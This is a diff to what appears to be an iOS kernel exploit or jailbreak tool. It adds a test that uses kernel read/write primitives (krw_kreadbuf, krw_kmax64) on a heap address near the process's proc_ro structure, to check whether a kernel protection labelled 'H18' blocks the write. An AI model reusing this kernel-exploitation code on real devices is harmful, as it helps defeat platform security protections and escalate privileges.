@@ -1809,6 +1809,42 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             socketActive ? 1 : 0, myProcRo, targetProcRo]];
     }
 
+    // B3c: kmax64 HEAP validation test (minimax hypothesis — pure H18 test)
+    // Try kmax64 with value=0 on a heap address. Since 0 < any existing value,
+    // the MAX is a no-op (data unchanged). If H18 blocks it → brk #0x800.
+    // If it succeeds → kmax64 BYPASSES H18 ANE validation for heap targets.
+    if (!escalated && [self chainLooksLikeKernelPointer:myProcRo]) {
+        uint64_t heapTestAddr = myProcRo + 0x30; // known heap address
+        BOOL isHeap = (heapTestAddr >> 32) != (scratch >> 32);
+        [self append:[NSString stringWithFormat:
+            @"B3c KMAX64_HEAP_TEST addr=%#llx isHeap=%d (noop: val=0)",
+            heapTestAddr, isHeap ? 1 : 0]];
+        if (isHeap) {
+            uint64_t beforeVal = 0;
+            krw_kreadbuf(heapTestAddr, &beforeVal, sizeof(beforeVal));
+            [self append:[NSString stringWithFormat:
+                @"B3c before=%#llx (kmax64 val=0 → MAX(before,0)=before → noop)",
+                beforeVal]];
+            int hStatus = krw_kmax64(heapTestAddr, 0);
+            [self append:[NSString stringWithFormat:
+                @"B3c KMAX64_HEAP status=%d error=%@",
+                hStatus, hStatus == KRWStatusOK ? @"none" : krw_last_error()]];
+            if (hStatus == KRWStatusOK) {
+                uint64_t afterVal = 0;
+                krw_kreadbuf(heapTestAddr, &afterVal, sizeof(afterVal));
+                BOOL unchanged = (beforeVal == afterVal);
+                [self append:[NSString stringWithFormat:
+                    @"B3c KMAX64_HEAP PASS after=%#llx unchanged=%d "
+                    @"→ H18 DOES NOT BLOCK kmax64 on heap!",
+                    afterVal, unchanged ? 1 : 0]];
+            } else {
+                [self append:@"B3c KMAX64_HEAP FAIL → H18 blocks kmax64 on heap too"];
+            }
+        } else {
+            [self append:@"B3c SKIP addr is not heap (unexpected)"];
+        }
+    }
+
     [self append:[NSString stringWithFormat:
         @"=== PHASE B COMPLETE === escalated=%d", escalated ? 1 : 0]];
 
